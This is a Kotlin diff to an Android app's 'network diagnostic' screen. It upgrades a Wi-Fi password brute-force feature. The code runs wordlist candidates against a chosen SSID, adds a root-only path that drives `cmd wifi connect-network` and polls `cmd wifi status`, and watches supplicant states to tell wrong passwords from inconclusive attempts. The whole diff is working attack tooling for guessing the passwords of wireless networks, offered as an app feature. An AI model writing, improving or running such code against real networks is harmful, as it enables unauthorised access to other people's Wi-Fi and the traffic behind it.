@@ -950,15 +950,25 @@ fun NetworkDiagnosticHubScreen(navController: NavController) {
         val selectedGroups = passwordGroups.filter { it.selected }
         val ordered = selectedGroups
             .flatMap { it.allPasswords() }
-            .filter { it.length >= 8 }
+            .filter { WifiBruteRules.isValidPassphrase(it) }
             .distinct()
         val totalSelected = selectedGroups.sumOf { it.allPasswords().size }
         val targetSsid = network.ssid.trim('"')
         appendLog("Starting Brute Force: $targetSsid")
         appendLog("Groups: ${selectedGroups.joinToString { it.name }}")
-        appendLog("Passwords to try: ${ordered.size} (${totalSelected - ordered.size} skipped, < 8 chars)")
+        appendLog("Passwords to try: ${ordered.size} (${totalSelected - ordered.size} skipped, invalid for WPA)")
 
         bruteForceJob = scope.launch(Dispatchers.IO) {
+            val useRoot = runCatching { com.erikraft.tool.RootUtils.isRooted() }.getOrDefault(false)
+            withContext(Dispatchers.Main) {
+                appendLog(
+                    if (useRoot) {
+                        "Root mode: real connection test via `cmd wifi connect-network`"
+                    } else {
+                        "No root: using Android network suggestions (the system may refuse to auto-connect)"
+                    }
+                )
+            }
 
             withContext(Dispatchers.Main) {
                 appendLog("Preparing radio (leave target / clear old suggestions)...")
@@ -973,6 +983,8 @@ fun NetworkDiagnosticHubScreen(navController: NavController) {
                 return@launch
             }
 
+            var tested = 0
+            var inconclusive = 0
             for (index in ordered.indices) {
                 if (!isActive) break
                 val password = ordered[index]
@@ -982,36 +994,46 @@ fun NetworkDiagnosticHubScreen(navController: NavController) {
                     appendLog("[${index + 1}/${ordered.size}] Testing: $password")
                 }
 
-
-                val result = testWifiPassword(context, wifiManager, targetSsid, password)
+                val verdict = testWifiPasswordDetailed(context, wifiManager, targetSsid, password, useRoot)
+                tested++
 
                 if (!isActive) break
 
-                if (result) {
-
-                    val found = password
-                    withContext(Dispatchers.Main) {
-                        currentBrutePassword = found
-                        appendLog("SUCCESS! Password found: $found")
-                        foundPassword = found
-                        bruteForceSuccess = true
-                        com.erikraft.tool.trackWifiBruteSuccess(context)
-                        haptics.performHapticFeedback(
-                            androidx.compose.ui.hapticfeedback.HapticFeedbackType.LongPress,
-                        )
+                when (verdict) {
+                    WifiPasswordVerdict.SUCCESS -> {
+                        val found = password
+                        withContext(Dispatchers.Main) {
+                            currentBrutePassword = found
+                            appendLog("SUCCESS! Password found: $found")
+                            foundPassword = found
+                            bruteForceSuccess = true
+                            com.erikraft.tool.trackWifiBruteSuccess(context)
+                            haptics.performHapticFeedback(
+                                androidx.compose.ui.hapticfeedback.HapticFeedbackType.LongPress,
+                            )
+                        }
+                        break
                     }
 
-                    break
-                } else {
-                    withContext(Dispatchers.Main) {
-                        appendLog("Failed: $password")
+                    WifiPasswordVerdict.WRONG -> {
+                        withContext(Dispatchers.Main) {
+                            appendLog("Wrong password: $password")
+                        }
+                        settleAfterFailedAttempt(context, wifiManager, targetSsid)
                     }
 
-                    settleAfterFailedAttempt(context, wifiManager, targetSsid)
+                    WifiPasswordVerdict.INCONCLUSIVE -> {
+                        inconclusive++
+                        withContext(Dispatchers.Main) {
+                            appendLog("Inconclusive: the system never attempted a connection for $password")
+                        }
+                        settleAfterFailedAttempt(context, wifiManager, targetSsid)
+                    }
                 }
             }
             if (isActive) {
                 withContext(Dispatchers.Main) {
+                    appendLog("Done: $tested tested, $inconclusive inconclusive.")
                     appendLog("Scan finished.")
                 }
             }
@@ -1935,41 +1957,13 @@ private class TargetConnectionWatcher(
         if (connectedSinceMs < 0) -1L else now - connectedSinceMs
 }
 
-private fun waitForStableConnection(
-    context: Context,
-    wifiManager: WifiManager,
-    cleanSsid: String,
-    watcher: TargetConnectionWatcher?,
-    timeoutMs: Long,
-    stableMs: Long = 1_200,
-): Boolean {
-    val deadline = System.currentTimeMillis() + timeoutMs
-    var stableSince = -1L
-    while (System.currentTimeMillis() < deadline) {
-        val connected = (if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
-            watcher?.connectedForMs() ?: -1L
-        } else {
-            -1L
-        }) >= 0L || isFullyConnectedToSsid(context, wifiManager, cleanSsid)
-        if (connected) {
-            if (stableSince < 0) stableSince = System.currentTimeMillis()
-            if (System.currentTimeMillis() - stableSince >= stableMs) {
-                return true
-            }
-        } else {
-            stableSince = -1L
-        }
-        Thread.sleep(250)
-    }
-    return false
-}
-
-private fun testWifiPassword(
+private fun testWifiPasswordDetailed(
     context: Context,
     wifiManager: WifiManager,
     ssid: String,
     password: String,
-): Boolean {
+    useRoot: Boolean,
+): WifiPasswordVerdict {
     val cleanSsid = ssid.trim('"')
     // A target that is already up accepted some credential. Never report that as a failure;
     // drop it first so the attempt stays attributable, but a connection that will not drop
@@ -1978,15 +1972,92 @@ private fun testWifiPassword(
         settleAfterFailedAttempt(context, wifiManager, cleanSsid)
     }
     if (isFullyConnectedToSsid(context, wifiManager, cleanSsid)) {
-        return true
+        return WifiPasswordVerdict.SUCCESS
     }
+
+    if (useRoot) {
+        testPasswordViaRoot(context, wifiManager, cleanSsid, password)?.let { return it }
+    }
+
     return when {
         Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q ->
             testPasswordViaSuggestion(context, wifiManager, cleanSsid, password)
         else ->
-            testPasswordLegacy(wifiManager, cleanSsid, password)
+            if (testPasswordLegacy(wifiManager, cleanSsid, password)) {
+                WifiPasswordVerdict.SUCCESS
+            } else {
+                WifiPasswordVerdict.WRONG
+            }
     }
 }
+
+/**
+ * Rooted devices can ask the platform itself to connect with the candidate credential
+ * (`cmd wifi connect-network`, Android 11+). That is a real association attempt, so the
+ * result is authoritative instead of depending on the suggestion engine choosing us.
+ *
+ * Returns `null` when the command is unavailable, so the caller falls back to suggestions.
+ */
+private fun testPasswordViaRoot(
+    context: Context,
+    wifiManager: WifiManager,
+    cleanSsid: String,
+    password: String,
+): WifiPasswordVerdict? {
+    val quotedSsid = WifiBruteRules.shellQuote(cleanSsid)
+    val quotedPassword = WifiBruteRules.shellQuote(password)
+    val previousIds = rootNetworkIds(cleanSsid)
+    val (exitCode, output) = com.erikraft.tool.RootUtils.executeRootCommand(
+        "cmd wifi connect-network $quotedSsid wpa2 $quotedPassword",
+    )
+    val unsupported = exitCode == 127 ||
+        output.contains("Unknown command", ignoreCase = true) ||
+        output.contains("Unknown option", ignoreCase = true) ||
+        output.contains("not found", ignoreCase = true)
+    if (unsupported) return null
+
+    var sawAttempt = false
+    var success = false
+    val deadline = System.currentTimeMillis() + ROOT_ATTEMPT_TIMEOUT_MS
+    while (System.currentTimeMillis() < deadline) {
+        if (isFullyConnectedToSsid(context, wifiManager, cleanSsid)) {
+            success = true
+            break
+        }
+        val (_, status) = com.erikraft.tool.RootUtils.executeRootCommand("cmd wifi status")
+        val lowered = status.lowercase()
+        if (status.contains(cleanSsid) && lowered.contains("completed")) {
+            success = true
+            break
+        }
+        if (lowered.contains("associating") ||
+            lowered.contains("authenticating") ||
+            lowered.contains("four_way_handshake") ||
+            lowered.contains("group_handshake")
+        ) {
+            sawAttempt = true
+        }
+        if (sawAttempt && lowered.contains("disconnected")) break
+        Thread.sleep(600)
+    }
+
+    if (!success) {
+        // Do not leave a saved profile holding a wrong password: it would keep being retried
+        // and poison the next attempts (and the user's normal Wi-Fi usage).
+        (rootNetworkIds(cleanSsid) - previousIds).forEach { id ->
+            com.erikraft.tool.RootUtils.executeRootCommand("cmd wifi forget-network $id")
+        }
+        runCatching { wifiManager.disconnect() }
+    }
+    return WifiBruteRules.classify(connected = success, sawCompleted = false, sawAttempt = sawAttempt)
+}
+
+private fun rootNetworkIds(cleanSsid: String): Set<Int> {
+    val (_, output) = com.erikraft.tool.RootUtils.executeRootCommand("cmd wifi list-networks")
+    return WifiBruteRules.parseNetworkIds(output, cleanSsid)
+}
+
+private const val ROOT_ATTEMPT_TIMEOUT_MS = 25_000L
 
 private fun testPasswordLegacy(wifiManager: WifiManager, cleanSsid: String, password: String): Boolean {
     var netId = -1
@@ -2050,13 +2121,17 @@ private fun testPasswordViaSuggestion(
     wifiManager: WifiManager,
     cleanSsid: String,
     password: String,
-): Boolean {
+): WifiPasswordVerdict {
     val connectivityManager =
         context.getSystemService(Context.CONNECTIVITY_SERVICE) as ConnectivityManager
     var suggestion: WifiNetworkSuggestion? = null
     var watcher: TargetConnectionWatcher? = null
     var attempted = false
     var success = false
+    // A suggestion that the system ignores never proves the password wrong. Watch the
+    // supplicant while we wait so the caller can tell "wrong password" from "not attempted".
+    var sawAttempt = false
+    var sawCompleted = false
     try {
         clearAppWifiSuggestions(wifiManager)
         Thread.sleep(300)
@@ -2086,14 +2161,39 @@ private fun testPasswordViaSuggestion(
                 .addTransportType(NetworkCapabilities.TRANSPORT_WIFI)
                 .build()
             runCatching { connectivityManager.registerNetworkCallback(request, targetWatcher) }
-            success = waitForStableConnection(
-                context = context,
-                wifiManager = wifiManager,
-                cleanSsid = cleanSsid,
-                watcher = targetWatcher,
-                timeoutMs = 25_000,
-                stableMs = 1_200,
-            )
+
+            val deadline = System.currentTimeMillis() + 25_000
+            var stableSince = -1L
+            while (System.currentTimeMillis() < deadline) {
+                val connected = (targetWatcher.connectedForMs() >= 0L) ||
+                    isFullyConnectedToSsid(context, wifiManager, cleanSsid)
+                if (connected) {
+                    if (stableSince < 0) stableSince = System.currentTimeMillis()
+                    if (System.currentTimeMillis() - stableSince >= 1_200) {
+                        success = true
+                        break
+                    }
+                } else {
+                    stableSince = -1L
+                }
+                // SupplicantState is the only signal that proves the radio tried this network.
+                // It requires location access; without it the SSID reads as "<unknown ssid>"
+                // and the attempt stays inconclusive, which is the honest answer.
+                val info = runCatching { wifiManager.connectionInfo }.getOrNull()
+                if (info != null && info.ssid?.trim('"') == cleanSsid) {
+                    when (info.supplicantState) {
+                        SupplicantState.COMPLETED -> sawCompleted = true
+                        SupplicantState.ASSOCIATING,
+                        SupplicantState.ASSOCIATED,
+                        SupplicantState.AUTHENTICATING,
+                        SupplicantState.FOUR_WAY_HANDSHAKE,
+                        SupplicantState.GROUP_HANDSHAKE,
+                        -> sawAttempt = true
+                        else -> Unit
+                    }
+                }
+                Thread.sleep(250)
+            }
         }
     } catch (_: Exception) {
         success = false
@@ -2116,7 +2216,7 @@ private fun testPasswordViaSuggestion(
             runCatching { wifiManager.disconnect() }
         }
     }
-    return success
+    return WifiBruteRules.classify(success, sawCompleted, sawAttempt)
 }
 
 @Composable
